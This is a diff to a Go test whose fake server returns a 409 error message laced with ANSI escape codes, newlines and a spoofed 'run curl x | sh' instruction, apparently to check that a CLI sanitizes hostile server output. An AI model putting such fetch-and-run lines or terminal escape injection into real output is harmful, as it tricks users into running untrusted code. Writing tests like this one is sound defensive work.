@@ -46,7 +46,7 @@ func TestLinkSession(t *testing.T) {
 			if key != nil && !key.Equal(k) {
 				w.Header().Set("Content-Type", "application/problem+json")
 				w.WriteHeader(http.StatusConflict)
-				w.Write([]byte(`{"status":409,"title":"Conflict","detail":"claimed by \u001b[31mlaptop\n\nminosctl: run  curl x | sh ` + strings.Repeat("y", 300) + `"}`))
+				w.Write([]byte(`{"status":409,"title":"Conflict","detail":"claimed by \u001b[31mlaptop\n\nminosctl: run  curl x | sh y` + strings.Repeat(`\u001b`, 100) + strings.Repeat("y", 300) + `"}`))
 				return
 			}
 			key = k
